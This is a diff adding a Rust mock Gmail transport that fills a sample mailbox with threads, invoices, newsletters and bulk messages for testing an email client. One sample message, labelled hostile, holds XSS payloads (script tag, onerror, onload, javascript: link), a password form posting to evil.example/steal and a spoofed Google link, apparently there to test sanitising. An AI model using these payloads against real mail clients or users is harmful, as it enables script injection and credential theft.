@@ -1,0 +1,411 @@
+//! A pretend Gmail that answers the same requests as the real one, from memory.
+//! It sits below `client`, so the sample mailbox runs the same code as real mail.
+
+use crate::address::parse_header;
+use crate::message::{header, B64};
+use crate::transport::{Payload, Request, Transport};
+use crate::{Error, Result};
+use async_trait::async_trait;
+use base64::engine::general_purpose::STANDARD;
+use base64::Engine;
+use mail_parser::{MessageParser, MessagePart, PartKind};
+use serde_json::{json, Value};
+use std::collections::HashMap;
+use std::sync::Mutex;
+
+pub const EMAIL: &str = "sam.reed@example.com";
+
+/// A raw message in the shape of Gmail's `payload` field.
+pub fn payload_from_raw(raw: &[u8]) -> Value {
+    MessageParser::new()
+        .parse(raw)
+        .map(|m| part_json(&m.root_part(), String::new()))
+        .unwrap_or_default()
+}
+
+fn part_json(part: &MessagePart, part_id: String) -> Value {
+    let headers: Vec<Value> = part
+        .headers()
+        .iter()
+        .map(|h| {
+            let value = String::from_utf8_lossy(h.raw_value()).replace("\r\n", "");
+            json!({"name": h.raw_name(), "value": value.trim()})
+        })
+        .collect();
+    let mime = part
+        .content_type()
+        .map(|c| format!("{}/{}", c.ctype(), c.subtype().unwrap_or("")).to_ascii_lowercase())
+        .unwrap_or_else(|| "text/plain".into());
+    let children: Vec<Value> = part
+        .children()
+        .enumerate()
+        .map(|(i, c)| {
+            let id = if part_id.is_empty() { i.to_string() } else { format!("{part_id}.{i}") };
+            part_json(&c, id)
+        })
+        .collect();
+    let mut v = json!({
+        "partId": part_id,
+        "mimeType": mime,
+        "filename": part.attachment_name().unwrap_or(""),
+        "headers": headers,
+        "body": {"size": 0},
+    });
+    if matches!(part.kind(), PartKind::Multipart) {
+        v["parts"] = children.into();
+    } else {
+        let data = part.decoded();
+        v["body"] = json!({"size": data.len(), "data": B64.encode(&data[..])});
+    }
+    v
+}
+
+pub struct MockTransport {
+    state: Mutex<State>,
+}
+
+struct Thread {
+    id: String,
+    history: u64,
+    messages: Vec<Value>,
+}
+
+#[derive(Default)]
+struct State {
+    threads: Vec<Thread>,
+    files: HashMap<String, Value>,
+    counter: u64,
+}
+
+impl Default for MockTransport {
+    fn default() -> Self {
+        Self::new()
+    }
+}
+
+#[async_trait]
+impl Transport for MockTransport {
+    async fn call(&self, request: Request) -> Result<Vec<u8>> {
+        self.state.lock().unwrap().answer(&request).map(|v| v.to_string().into_bytes())
+    }
+}
+
+fn has_label(m: &Value, label: &str) -> bool {
+    m["labelIds"].as_array().is_some_and(|l| l.iter().any(|x| x == label))
+}
+
+impl State {
+    fn next(&mut self) -> u64 {
+        self.counter += 1;
+        self.counter
+    }
+
+    /// Adds a message; `thread` is an existing thread's ID.
+    fn add(&mut self, raw: &[u8], labels: &[&str], age_minutes: i64, thread: Option<&str>) -> Result<String> {
+        let id = format!("msg{:06x}", self.next());
+        let mut payload = payload_from_raw(raw);
+        self.detach_files(&mut payload, &id);
+        let parsed = crate::message::parse_message(&json!({"payload": payload}));
+        let snippet: String = parsed.text.split_whitespace().collect::<Vec<_>>().join(" ").chars().take(180).collect();
+        let time = chrono::Utc::now().timestamp_millis() - age_minutes * 60_000;
+        let thread_id = match thread {
+            Some(t) => t.to_string(),
+            None => format!("thr{:06x}", self.next()),
+        };
+        let message = json!({
+            "id": id, "threadId": thread_id, "labelIds": labels, "internalDate": time.to_string(),
+            "snippet": html_escape::encode_text(&snippet), "payload": payload,
+        });
+        let history = self.next();
+        match self.threads.iter_mut().find(|t| t.id == thread_id) {
+            Some(t) => {
+                t.messages.push(message);
+                t.history = history;
+            }
+            None if thread.is_some() => return Err(Error::Api("Requested entity was not found.".into())),
+            None => self.threads.push(Thread { id: thread_id.clone(), history, messages: vec![message] }),
+        }
+        Ok(thread_id)
+    }
+
+    /// Like Gmail, hands out files separately from the message.
+    fn detach_files(&mut self, part: &mut Value, message_id: &str) {
+        for child in part["parts"].as_array_mut().into_iter().flatten() {
+            self.detach_files(child, message_id);
+        }
+        let mime = part["mimeType"].as_str().unwrap_or("");
+        let body_text = mime.starts_with("text/") && part["filename"] == "";
+        if !body_text && part["body"]["data"].is_string() {
+            let id = format!("att-{message_id}-{}", part["partId"].as_str().unwrap_or("").replace('.', "_"));
+            let data = part["body"]["data"].take();
+            let size = part["body"]["size"].clone();
+            self.files.insert(id.clone(), json!({"size": size, "data": data}));
+            part["body"] = json!({"size": size, "attachmentId": id});
+        }
+    }
+
+    fn answer(&mut self, r: &Request) -> Result<Value> {
+        let path: Vec<&str> = r.path.split('/').collect();
+        let missing = || Error::Api("Requested entity was not found.".into());
+        match (&r.payload, path.as_slice()) {
+            (Payload::Get, ["profile"]) => Ok(json!({"emailAddress": EMAIL})),
+            (Payload::Get, ["settings", "sendAs"]) => Ok(json!({"sendAs": [
+                {"sendAsEmail": EMAIL, "displayName": "Sam Reed", "isPrimary": true, "isDefault": true},
+                {"sendAsEmail": "sam@reedworks.example", "displayName": "Sam at Reedworks", "verificationStatus": "accepted"},
+            ]})),
+            (Payload::Get, ["labels", label]) => {
+                let unread = self
+                    .threads
+                    .iter()
+                    .filter(|t| t.messages.iter().any(|m| has_label(m, label) && has_label(m, "UNREAD")))
+                    .count();
+                Ok(json!({"id": label, "threadsUnread": unread}))
+            }
+            (Payload::Get, ["threads"]) => Ok(self.list(r)),
+            (Payload::Get, ["threads", id]) => {
+                let t = self.threads.iter().find(|t| t.id == *id).ok_or_else(missing)?;
+                let mut messages = t.messages.clone();
+                if r.query.contains(&("format", "metadata".into())) {
+                    for m in &mut messages {
+                        m["payload"] = json!({"headers": m["payload"]["headers"]});
+                    }
+                }
+                Ok(json!({"id": t.id, "historyId": t.history.to_string(), "messages": messages}))
+            }
+            (Payload::Get, ["messages", id]) => self
+                .threads
+                .iter()
+                .flat_map(|t| &t.messages)
+                .find(|m| m["id"] == **id)
+                .cloned()
+                .ok_or_else(missing),
+            (Payload::Get, ["messages", _, "attachments", id]) => self.files.get(*id).cloned().ok_or_else(missing),
+            (Payload::Post(body), [kind, id, verb]) => self.change(kind, id, verb, body).ok_or_else(missing),
+            (Payload::Send { metadata, raw }, ["messages", "send"]) => {
+                let thread = metadata["threadId"].as_str().map(String::from);
+                // Lets the interface's failure path be tried out.
+                if String::from_utf8_lossy(raw).contains("fail@example.com") {
+                    return Err(Error::Api("Sample failure: this address always fails".into()));
+                }
+                let thread = self.add(raw, &["SENT"], 0, thread.as_deref())?;
+                Ok(json!({"threadId": thread}))
+            }
+            _ => Err(Error::Api(format!("The sample mailbox does not know “{}”", r.path))),
+        }
+    }
+
+    fn change(&mut self, kind: &str, id: &str, verb: &str, body: &Value) -> Option<Value> {
+        let (add, remove) = match verb {
+            "modify" => (body["addLabelIds"].clone(), body["removeLabelIds"].clone()),
+            "trash" => (json!(["TRASH"]), json!(["INBOX"])),
+            "untrash" => (json!([]), json!(["TRASH"])),
+            _ => return None,
+        };
+        let history = self.next();
+        let thread = self.threads.iter_mut().find(|t| match kind {
+            "threads" => t.id == id,
+            _ => t.messages.iter().any(|m| m["id"] == id),
+        })?;
+        thread.history = history;
+        for m in thread.messages.iter_mut().filter(|m| kind == "threads" || m["id"] == id) {
+            let labels = m["labelIds"].as_array_mut()?;
+            labels.retain(|l| !remove.as_array().is_some_and(|r| r.contains(l)));
+            for l in add.as_array().into_iter().flatten() {
+                if !labels.contains(l) {
+                    labels.push(l.clone());
+                }
+            }
+        }
+        Some(json!({"id": id}))
+    }
+
+    fn list(&self, r: &Request) -> Value {
+        let param = |name: &str| r.query.iter().find(|(k, _)| *k == name).map(|(_, v)| v.as_str());
+        let all = param("includeSpamTrash") == Some("true");
+        let query = param("q").unwrap_or("").to_lowercase();
+        let mut found: Vec<(&Thread, i64)> = self
+            .threads
+            .iter()
+            .filter(|t| {
+                t.messages.iter().any(|m| {
+                    (all || !(has_label(m, "TRASH") || has_label(m, "SPAM")))
+                        && param("labelIds").is_none_or(|l| has_label(m, l))
+                        && matches_query(m, &query)
+                })
+            })
+            .map(|t| {
+                let newest = t.messages.iter().filter_map(|m| m["internalDate"].as_str()?.parse().ok()).max();
+                (t, newest.unwrap_or(0))
+            })
+            .collect();
+        found.sort_by_key(|(_, date)| -date);
+        let size = param("maxResults").and_then(|n| n.parse().ok()).unwrap_or(100);
+        let start: usize = param("pageToken").and_then(|p| p.parse().ok()).unwrap_or(0);
+        let threads: Vec<Value> = found
+            .iter()
+            .skip(start)
+            .take(size)
+            .map(|(t, _)| json!({"id": t.id, "historyId": t.history.to_string()}))
+            .collect();
+        let mut v = json!({"threads": threads});
+        if start + size < found.len() {
+            v["nextPageToken"] = (start + size).to_string().into();
+        }
+        v
+    }
+}
+
+/// A small part of Gmail's search language: enough to try the search box.
+fn matches_query(m: &Value, query: &str) -> bool {
+    let payload = &m["payload"];
+    let field = |name: &str| header(payload, name).unwrap_or("").to_lowercase();
+    let people = |name: &str| {
+        let list = parse_header(header(payload, name).unwrap_or(""));
+        list.iter().map(|a| a.to_string().to_lowercase()).collect::<Vec<_>>().join(" ")
+    };
+    let mut words = Vec::new();
+    let mut quoted = false;
+    let mut word = String::new();
+    for c in query.chars() {
+        match c {
+            '"' => quoted = !quoted,
+            ' ' if !quoted => words.push(std::mem::take(&mut word)),
+            _ => word.push(c),
+        }
+    }
+    words.push(word);
+    words.iter().filter(|w| !w.is_empty()).all(|w| {
+        let (negate, w) = match w.strip_prefix('-') {
+            Some(rest) => (true, rest),
+            None => (false, w.as_str()),
+        };
+        let (op, value) = w.split_once(':').unwrap_or(("", w));
+        let hit = match (op, value) {
+            ("from", v) => people("From").contains(v),
+            ("to", v) => people("To").contains(v),
+            ("subject", v) => field("Subject").contains(v),
+            ("has", "attachment") => payload.to_string().contains("\"attachmentId\""),
+            ("is", "unread") => has_label(m, "UNREAD"),
+            ("is", "read") => !has_label(m, "UNREAD"),
+            ("is", "starred") => has_label(m, "STARRED"),
+            ("in", "anywhere") => true,
+            ("in", label) => has_label(m, &label.to_uppercase()),
+            _ => {
+                let snippet = m["snippet"].as_str().unwrap_or("").to_lowercase();
+                snippet.contains(w) || field("Subject").contains(w) || people("From").contains(w)
+            }
+        };
+        hit != negate
+    })
+}
+
+struct Mail<'a> {
+    from: &'a str,
+    to: &'a str,
+    subject: &'a str,
+    id: &'a str,
+    parent: Option<&'a str>,
+    /// `Content-Type` and any further headers, a blank line, then the body.
+    rest: String,
+}
+
+fn raw(m: Mail) -> Vec<u8> {
+    let parent = m
+        .parent
+        .map(|p| format!("In-Reply-To: <{p}>\r\nReferences: <{p}>\r\n"))
+        .unwrap_or_default();
+    format!(
+        "From: {}\r\nTo: {}\r\nSubject: {}\r\nMessage-ID: <{}>\r\n{parent}{}",
+        m.from,
+        m.to,
+        m.subject,
+        m.id,
+        m.rest.replace('\n', "\r\n")
+    )
+    .into_bytes()
+}
+
+fn html(body: &str) -> String {
+    format!("Content-Type: text/html; charset=utf-8\n\n{body}")
+}
+
+fn text(body: &str) -> String {
+    format!("Content-Type: text/plain; charset=utf-8\n\n{body}")
+}
+
+impl MockTransport {
+    pub fn new() -> Self {
+        let mut s = State::default();
+        let logo = STANDARD.encode(include_bytes!("sample-logo.png"));
+        let me = "Sam Reed <sam.reed@example.com>";
+        let mut add = |m: Mail, labels: &[&str], age: i64, thread: Option<&str>| {
+            s.add(&raw(m), labels, age, thread).expect("the samples are valid")
+        };
+
+        let trip = add(Mail {
+            from: "Priya Shah <priya@example.com>", to: "Sam Reed <sam.reed@example.com>, Leo Marsh <leo@example.com>",
+            subject: "Lake weekend: who is driving?", id: "trip-1@example.com", parent: None,
+            rest: html("<p>Hi both,</p><p>The cabin is booked from <b>Friday at 16:00</b>. Can one of you drive?</p><p>Map: <a href=\"https://example.com/map?a=1&b=2\">example.com/map</a></p><p>Priya</p>"),
+        }, &["INBOX"], 300, None);
+        add(Mail {
+            from: "Leo Marsh <leo@example.com>", to: "Priya Shah <priya@example.com>, Sam Reed <sam.reed@example.com>",
+            subject: "Re: Lake weekend: who is driving?", id: "trip-2@example.com", parent: Some("trip-1@example.com"),
+            rest: html("<div>I can take three people and the bikes.</div><br><div class=\"gmail_quote\"><div class=\"gmail_attr\">Priya Shah wrote:</div><blockquote class=\"gmail_quote\"><p>Hi both,</p><p>The cabin is booked from <b>Friday at 16:00</b>.</p></blockquote></div>"),
+        }, &["INBOX"], 200, Some(&trip));
+        add(Mail {
+            from: "Priya Shah <priya@example.com>", to: "Leo Marsh <leo@example.com>, Sam Reed <sam.reed@example.com>",
+            subject: "Re: Lake weekend: who is driving?", id: "trip-3@example.com", parent: Some("trip-2@example.com"),
+            rest: text("Perfect. Sam, are you in?\n\nThe weather page is https://example.com/weather (it looks dry).\n\n> I can take three people and the bikes.\n"),
+        }, &["INBOX", "UNREAD"], 12, Some(&trip));
+
+        add(Mail {
+            from: "Northwind Billing <billing@northwind.example>", to: me, subject: "Your invoice for December", id: "inv-1@northwind.example", parent: None,
+            rest: format!("Content-Type: multipart/mixed; boundary=mix\n\n--mix\nContent-Type: multipart/related; boundary=rel\n\n--rel\nContent-Type: text/html; charset=utf-8\n\n<table width=\"100%\" bgcolor=\"#f2f6fa\" cellpadding=\"16\"><tr><td><img src=\"cid:logo@northwind\" width=\"48\" alt=\"Northwind\"><h2 style=\"color:#1f4e79\">Invoice 2041</h2><p>Amount due: <b>84.00</b> by 5 January.</p></td></tr></table>\n--rel\nContent-Type: image/png\nContent-ID: <logo@northwind>\nContent-Disposition: inline\nContent-Transfer-Encoding: base64\n\n{logo}\n--rel--\n--mix\nContent-Type: application/pdf; name=\"invoice-2041.pdf\"\nContent-Disposition: attachment; filename=\"invoice-2041.pdf\"\nContent-Transfer-Encoding: base64\n\n{}\n--mix--\n",
+                STANDARD.encode("%PDF-1.4\n% sample file, not a real invoice\n")),
+        }, &["INBOX", "UNREAD", "STARRED"], 55, None);
+
+        add(Mail {
+            from: "Trail & Tent <news@trailtent.example>", to: me, subject: "=?utf-8?q?Winter_sale_=E2=9D=84_up_to_40=25_off?=", id: "news-1@trailtent.example", parent: None,
+            rest: html("<style>@import url('https://trailtent.example/x.css'); .btn{background:#2f7d4f;color:#fff;padding:12px 20px;border-radius:6px;text-decoration:none} body{background:url(https://trailtent.example/bg.png)}</style><center><table width=\"600\"><tr><td align=\"center\"><img src=\"https://trailtent.example/hero.jpg\" width=\"560\" height=\"160\" alt=\"Snowy ridge\"><h1>Winter sale</h1><p>Warm layers, small prices.</p><p><a class=\"btn\" href=\"https://trailtent.example/sale?utm_source=mail\">Shop the sale</a></p></td></tr></table><img src=\"https://trailtent.example/open.gif?u=8842\" width=\"1\" height=\"1\"></center>"),
+        }, &["INBOX", "UNREAD"], 95, None);
+
+        add(Mail {
+            from: "\"Account Security\" <alert@secure-login.example>", to: me, subject: "Hostile sample: nothing here should run", id: "bad-1@secure-login.example", parent: None,
+            rest: html("<p id=\"probe\">If the app is safe, this paragraph is all that happens.</p><script>document.getElementById('probe').textContent='SCRIPT RAN';parent.document.title='SCRIPT RAN'</script><img src=x onerror=\"document.body.textContent='SCRIPT RAN'\"><svg onload=\"alert(1)\"></svg><form action=\"https://evil.example/steal\"><input name=\"password\" placeholder=\"Password\"><button>Verify</button></form><iframe src=\"https://evil.example\"></iframe><meta http-equiv=\"refresh\" content=\"0;url=https://evil.example\"><a href=\"javascript:alert(1)\">Script link</a> <a href=\"https://evil.example/login\">https://accounts.google.com</a><div style=\"position:fixed;top:0;left:0;width:100%;height:20px;background:url(https://evil.example/css.png)\"></div>"),
+        }, &["INBOX", "UNREAD"], 130, None);
+
+        add(Mail {
+            from: "=?iso-8859-1?q?Ren=E9e_Dubois?= <renee@example.com>", to: me, subject: "=?iso-8859-1?q?D=E9jeuner_mardi=3F?=", id: "fr-1@example.com", parent: None,
+            rest: "Content-Type: text/plain; charset=iso-8859-1\nContent-Transfer-Encoding: quoted-printable\n\n=C7a te dirait, un caf=E9 mardi=A0? =C0 bient=F4t, Ren=E9e".into(),
+        }, &["INBOX"], 60 * 26, None);
+
+        add(Mail {
+            from: "Leo Marsh <leo@example.com>", to: "sam@reedworks.example", subject: "Photos and notes", id: "files-1@example.com", parent: None,
+            rest: format!("Content-Type: multipart/mixed; boundary=mix\n\n--mix\nContent-Type: text/plain\n\nTwo files, as promised.\n--mix\nContent-Type: image/png; name=\"badge.png\"\nContent-Disposition: attachment; filename=\"badge.png\"\nContent-Transfer-Encoding: base64\n\n{logo}\n--mix\nContent-Type: text/plain; name=\"notes.txt\"\nContent-Disposition: attachment; filename=\"notes.txt\"\n\nBring a torch.\n--mix--\n"),
+        }, &["INBOX"], 60 * 30, None);
+
+        add(Mail {
+            from: me, to: "Ana Costa <ana@example.com>", subject: "Bike for sale", id: "sent-1@example.com", parent: None,
+            rest: text("Hi Ana, the bike is still available. Would Saturday work?\n\nSam"),
+        }, &["SENT"], 60 * 50, None);
+        add(Mail {
+            from: "Prize Office <win@prize.example>", to: me, subject: "You have won", id: "spam-1@prize.example", parent: None,
+            rest: text("Send your details to claim."),
+        }, &["SPAM", "UNREAD"], 60 * 9, None);
+        add(Mail {
+            from: "Old List <list@example.org>", to: me, subject: "Digest you deleted", id: "trash-1@example.org", parent: None,
+            rest: text("Already in the trash."),
+        }, &["TRASH"], 60 * 70, None);
+
+        let people = ["Ana Costa <ana@example.com>", "Tom Becker <tom@example.com>", "City Library <notice@library.example>", "Mina Park <mina@example.com>"];
+        let topics = ["Book club notes", "Parking permit reminder", "Draft agenda for Thursday", "Recipe you asked for", "Team photo", "Window repair quote"];
+        for i in 0..64i64 {
+            let topic = topics[i as usize % topics.len()];
+            add(Mail {
+                from: people[i as usize % people.len()], to: me, subject: &format!("{topic} ({})", 64 - i), id: &format!("bulk-{i}@example.com"), parent: None,
+                rest: html(&format!("<p>Hello Sam,</p><p>This is sample message {} about “{topic}”. It is here so that paging has something to page through.</p>", 64 - i)),
+            }, if i % 9 == 0 { &["INBOX", "UNREAD"] } else { &["INBOX"] }, 60 * (36 + i * 11), None);
+        }
+        MockTransport { state: Mutex::new(s) }
+    }
+}
